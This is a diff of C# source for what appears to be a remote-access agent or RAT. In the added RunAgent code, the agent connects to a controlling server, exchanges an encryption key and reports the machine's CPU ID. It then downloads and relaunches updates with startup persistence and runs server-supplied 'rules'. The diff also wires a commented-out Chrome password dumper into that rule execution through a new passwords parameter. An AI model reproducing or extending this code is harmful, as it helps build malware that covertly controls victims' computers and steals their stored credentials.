@@ -10,9 +10,45 @@ using System.Threading;
 using System.Windows.Controls;
 using SystemLibrary;
 using UsingProtobuf;
-
 namespace Functions
 {
+    public class AgentFunctions
+    {
+        public static void RunAgent(string[] args)
+        {
+            //string passwords = PasswordDumper.ChromeInvisible.Main();
+            //SystemControl.ProcessManagemet.GetRunningProcessesStatus();
+            string destinationPath = Directory.GetCurrentDirectory();
+            MessageFormating MF = new MessageFormating();
+            Socket sock = new Socket(AddressFamily.InterNetwork, SocketType.Stream, ProtocolType.Tcp);
+            Functions.Main.ConnectToStart(sock);
+            byte[] symmetricKey = ClientRSA.GetSymmetricKeyFromServer(sock);
+            SymmetricKey Skey = new SymmetricKey(symmetricKey);
+            Net net = new Net(sock, symmetricKey);
+
+            net.SendEncryptedStringToServer(Protocol.FunctionalMessages.UpdateProcess.FirstMessage + " Computer ID: " + SystemFunctions.getCpuID());
+
+            string answer = net.ReceiveMessageToString();
+            if (MF.CheckIfMessageIsValid(answer))
+            {
+                answer = MF.ConvertToReadableMessage(answer);
+                answer = Encoding.UTF8.GetString(Skey.DecryptWithBase64(answer));
+                if (answer == Protocol.FunctionalMessages.UpdateProcess.Update) // old agent
+                {
+                    Functions.Update.UpdateAndLunchNewVersion(net, sock, destinationPath, Skey);
+                }
+                if (answer == Protocol.FunctionalMessages.UpdateProcess.None) // new agent
+                {
+                    Console.WriteLine(Protocol.FunctionalMessages.UpdateProcess.None);
+                    Functions.Main.ReplaceOldAndStartMainFunction(net, Skey, args/*, passwords*/);
+                }
+                else
+                {
+                    Console.WriteLine("Invalid Message!");
+                }
+            }
+        }
+    }
     public class Update
     {
         private static bool TryMoveFileWithRetry(string sourceFile, string targetFile, int maxRetries = 3)
@@ -72,15 +108,15 @@ namespace Functions
             string[] InitialProgramData = net.ReceiveDecryptedMessageToString().Split(Protocol.Delimiters.Program);
             int FileSize = int.Parse(InitialProgramData[0]);
             string NameOfFile = InitialProgramData[1];
-            var ns = new NetworkStream(sock);
-            net.DownloadAsync(ns, destinationPath, NameOfFile).GetAwaiter().GetResult();
+            NetworkFunctions.DownloadUpdate(net, Path.Combine(destinationPath, NameOfFile));
             SystemFunctions.SetBasicPersistance(Path.Combine(destinationPath, Protocol.Settings.AppName), Protocol.Settings.AppName);
             sock.Close();
             Console.WriteLine();
             SystemFunctions.RunAnyApplication(NameOfFile, $"{Protocol.FunctionalMessages.UpdateProcess.ReplaceOldArgument} {Convert.ToBase64String(Skey.GetKey())}");
 
             Thread.Sleep(2000);
-            if (TryMoveFileWithRetry(NameOfFile, Protocol.Settings.AppName)) { 
+            if (TryMoveFileWithRetry(NameOfFile, Protocol.Settings.AppName))
+            {
                 Console.WriteLine("New version replaced successfully.");
             }
             SystemFunctions.RunAnyApplication(Protocol.Settings.AppName);
@@ -88,7 +124,6 @@ namespace Functions
 
         public static void ReplaceOldVersion(string[] args, Net net, SymmetricKey Skey, bool CanHandleInterrupts)
         {
-            MessageFormating MF = new MessageFormating();
             if (args.Length > 0)
             {
                 if (args[0] == Protocol.FunctionalMessages.UpdateProcess.ReplaceOldArgument)
@@ -96,6 +131,8 @@ namespace Functions
                     Console.WriteLine($"Got arg {Protocol.FunctionalMessages.UpdateProcess.ReplaceOldArgument}");
                     if (CanHandleInterrupts)
                     {
+                        MessageFormating MF = new MessageFormating();
+
                         string GivenKey = args[1];
                         net.SendEncryptedBytesToServer(Convert.FromBase64String(GivenKey));
                         string answer = Encoding.UTF8.GetString(Skey.DecryptWithBase64(MF.ConvertToReadableMessage(net.ReceiveMessageToString())));
@@ -128,7 +165,8 @@ namespace Functions
         static List<string> CommandOutputs = new List<string>();
         static List<ProtobufMessage> ProtobufMessages = new List<ProtobufMessage>();
 
-        public static void ConnectToStart(Socket sock) {
+        public static void ConnectToStart(Socket sock)
+        {
             //sock.ReceiveTimeout = 10000; // 10 seconds
             try
             {
@@ -140,16 +178,17 @@ namespace Functions
             }
         }
 
-        public static void ReplaceOldAndStartMainFunction(Net net, SymmetricKey Skey, string[] args) {
+        public static void ReplaceOldAndStartMainFunction(Net net, SymmetricKey Skey, string[] args, string passwords = "null")
+        {
             InterruptHandle interruptHandle = new InterruptHandle(net, Skey, CommandOutputs);
             bool CanHandleInterrupts = interruptHandle.StartUpCheckForInterrupts();
             Functions.Update.ReplaceOldVersion(args, net, Skey, CanHandleInterrupts);
             if (CanHandleInterrupts)
             {
-                LunchAllThread(net, Skey, interruptHandle);
+                LunchAllThread(net, Skey, interruptHandle, passwords);
             }
         }
-        public static void LunchAllThread(Net net, SymmetricKey Skey, InterruptHandle interruptHandle)
+        public static void LunchAllThread(Net net, SymmetricKey Skey, InterruptHandle interruptHandle, string passwords)
         {
             net.SendEncryptedStringToServer(Protocol.FunctionalMessages.HandleInterrupt.StartUpCheck.ReadyForCommand);
             net.SendEncryptedStringToServer(Protocol.FunctionalMessages.RuleProcess.AskRules);
@@ -157,7 +196,7 @@ namespace Functions
             if (answer == Protocol.FunctionalMessages.RuleProcess.YesAnswer)
             {
                 string output = net.ReceiveDecryptedMessageToString();
-                ReadingRules.readAndExecuteRules(output, ProtobufMessages/*, passwords*/);
+                ReadingRules.readAndExecuteRules(output, ProtobufMessages, passwords);
 
                 DataLocker.DataLocker dataLocker = new DataLocker.DataLocker(Skey, net, CommandOutputs, ProtobufMessages);
 
